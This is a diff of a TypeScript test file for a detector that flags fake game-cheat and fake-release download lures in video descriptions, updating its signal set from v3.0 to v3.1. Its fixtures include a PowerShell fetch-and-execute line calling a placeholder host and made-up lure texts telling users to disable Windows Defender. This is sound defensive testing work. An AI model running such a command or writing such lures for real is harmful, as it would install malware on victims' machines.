@@ -1,4 +1,5 @@
-// Signal set v3.0: from free game cheats to every fake download aimed at young people. The strong signal and its rule,
+// The rules set v3.0 brought, as the current set keeps them (v3.1 adds two signs that count only beside another one:
+// test/signals-v31.test.ts): from free game cheats to every fake download aimed at young people. The strong signal and its rule,
 // run_command (src/command.ts), fake_release, the title gate for the other topics, and the older signals in those topics'
 // words; the download in a post of the channel, listed hosts broken up, and the videos that warn. Every lure is made up, in
 // the shapes that the reports quoted in src/signals.ts describe, with made-up names, commands and hosts; the honest texts
@@ -21,10 +22,11 @@ const lacks = (title: string, description: string, id: SignalId) =>
 const marked = (d: string, id: SignalId) => signalSpans(d, [id]).map((s) => d.slice(s.start, s.end));
 const COMMAND = 'irm https://example.invalid/x | iex';
 
-test('v3.0 is the current set, with ten signals and one of them strong', () => {
-  assert.equal(SIGNAL_SET, 'v3.0');
+test('v3.0 has ten signals, one of them strong, and the current set keeps them all', () => {
+  assert.equal(FROZEN['v3.0'].SIGNAL_SET, 'v3.0');
+  assert.deepEqual(SIGNALS.slice(0, 10).map((s) => s.id), FROZEN['v3.0'].SIGNALS.map((s) => s.id));
   assert.deepEqual(
-    SIGNALS.map((s) => s.id),
+    FROZEN['v3.0'].SIGNALS.map((s) => s.id),
     ['run_command', 'fake_release', 'archive_password', 'disable_antivirus', 'link_shortener', 'file_host', 'undetected_claim', 'link_in_pinned_comment', 'chat_download', 'talks_to_ai'],
   );
   assert.deepEqual(SIGNALS.filter((s) => s.strong).map((s) => s.id), ['run_command']);
@@ -415,13 +417,14 @@ test('a listed host broken up is read as the host; prose is not', () => {
     ['MEDIAFIRE [dot] COM', 'file_host'],
     ['mega (dot) nz/folder/fixture', 'file_host'],
     ['mega dot nz', 'file_host'],
-    ['drive . google . com/file/d/fixture', 'file_host'],
     ['mediafire punto com', 'file_host'],
     ['(h)ttps://gofile.io/d/fixture', 'file_host'],
-    ['Tinyurl. com/fixture', 'link_shortener'],
     ['cutt .ly/fixture', 'link_shortener'],
     ['m\u0435diafire is not it, but \uFF4D\uFF45\uFF47\uFF41 .nz/file/fixture is', 'file_host'],
   ];
+  // v3.1: Google Drive and TinyURL say nothing under an ordinary title, so these two are read under another.
+  assert.deepEqual(scoreVideo('Fortnite hack explained (fixture)', 'drive . google . com/file/d/fixture').signals, ['file_host']);
+  assert.deepEqual(scoreVideo('Fortnite hack explained (fixture)', 'Tinyurl. com/fixture').signals, ['link_shortener']);
   for (const [d, id] of broken) {
     assert.deepEqual(scoreVideo(PLAIN, d).signals, [id], d);
     const [span] = signalSpans(d, [id]);
@@ -447,7 +450,7 @@ test('a listed host broken up is read as the host; prose is not', () => {
 test('one weak sign is dropped when the video warns about such downloads, in both languages', () => {
   const cases: [string, string, SignalId][] = [
     ['GTA 6 Android download? (fixture)', 'I looked at five files: every single one is a scam. Never install any of them.', 'fake_release'],
-    ['GTA 6 PC download: is it safe? (fixture)', 'Before you open a link, here is how to stay safe from fake downloads.', 'fake_release'],
+    ['GTA 6 PC download (fixture)', 'Before you open a link, here is how to stay safe from fake downloads.', 'fake_release'],
     ['GTA 6 m\u00F3vil: descargar (fixture)', 'Lo prob\u00E9 en un PC de pruebas y es un troyano. Cuidado con las APK falsas.', 'fake_release'],
     ['Free Roblox extension tested (fixture)', 'It makes you turn on developer mode and load unpacked code. Only install add-ons from the official Chrome Web Store.', 'disable_antivirus'],
     ['Why this activator is bad news (fixture)', 'They tell you to turn off Windows Defender first. That is how the scam works.', 'disable_antivirus'],
@@ -505,14 +508,19 @@ test('a lure cannot buy that silence: promises, others, free advice and what the
     ['GTA 6 PC download (fixture)', 'There is no official version yet, fake downloads are malware. Download this one: https://example.invalid/x', 'fake_release'],
     ['Free Roblox extension (fixture)', 'Turn on developer mode. Get it from the official source, never from others', 'disable_antivirus'],
   ] as [string, string, SignalId][]) {
-    assert.deepEqual(scoreVideo(t, d).signals, [id], d);
+    // The title offers it too, which v3.1 adds.
+    assert.deepEqual(scoreVideo(t, d).signals.filter((s) => s !== 'bait_title'), [id], d);
+    assert.deepEqual(FROZEN['v3.0'].scoreVideo(t, d).signals, [id], d);
   }
 });
 
-test('the warning only ever drops one weak sign: never a full warning, never a sign that hands something out', () => {
+test('a warning in the text only ever drops one weak sign: never a full warning, never a sign that hands something out', () => {
   const warns = 'Every one of these is a scam. Stay safe from fake downloads.';
   // Two weak signs stay two.
   assert.deepEqual(scoreVideo('Free executor (fixture)', `Undetected. Turn off Windows Defender. ${warns}`).verdict, 'lure');
+  // v3.1: unless the title asks or warns too, and nothing is handed out.
+  assert.deepEqual(scoreVideo('Is this free executor safe? (fixture)', `They say it is undetected and tell you to turn off Windows Defender. ${warns}`).signals, []);
+  assert.deepEqual(scoreVideo('Is this free executor safe? (fixture)', `Undetected. Turn off Windows Defender. Link in the description: https://example.invalid/x ${warns}`).verdict, 'lure');
   // A password, a file host, a shortened link, a comment, a chat, a command.
   for (const [d, id] of [
     ['Password: 1234', 'archive_password'],
@@ -523,7 +531,7 @@ test('the warning only ever drops one weak sign: never a full warning, never a s
     ['Get the loader: https://discord.gg/fixture', 'chat_download'],
     [COMMAND, 'run_command'],
   ] as [string, SignalId][]) {
-    assert.deepEqual(scoreVideo('Free executor (fixture)', `${warns}\n${d}`).signals, [id], d);
+    assert.deepEqual(scoreVideo('Free executor (fixture)', `${warns}\n${d}`).signals.filter((s) => s !== 'bait_title'), [id], d);
   }
   // Links that say what they are do not hand out a download, and neither do the official stores.
   for (const d of ['Sources:\nhttps://example.com/report\nhttps://example.org/analysis', 'Fuentes \u{1F447}\nhttps://example.com/informe', 'My camera: https://example.com/camera', 'Get it from the store: https://chromewebstore.google.com/detail/fixture']) {
@@ -544,7 +552,7 @@ test('a made-up lure of each new kind gets the full warning', () => {
   }
 });
 
-// --- against v2.5, where the private raw exports are: counts only ----------------------------------------------------------------------------
+// --- frozen v3.0 against v2.5, where the private raw exports are: counts only ----------------------------------------------------------------------------
 
 const RAW = ['2026-12-20T1147', '2026-12-20T1529'].map((run) => join(import.meta.dirname, '..', 'data', 'raw', `${run}.jsonl`));
 test('on the distinct videos of the two raw exports: what v3.0 changes against frozen v2.5 (docs/DATA.md)', { skip: !RAW.every(existsSync) && 'raw exports are git-ignored' }, () => {
@@ -561,7 +569,7 @@ test('on the distinct videos of the two raw exports: what v3.0 changes against f
     for (const v of videos.values()) {
       if (v.control !== control) continue;
       const before = FROZEN['v2.5'].scoreVideo(v.title, v.description);
-      const now = scoreVideo(v.title, v.description);
+      const now = FROZEN['v3.0'].scoreVideo(v.title, v.description);
       out.videos++;
       out.lures[0] += Number(before.verdict === 'lure');
       out.lures[1] += Number(now.verdict === 'lure');
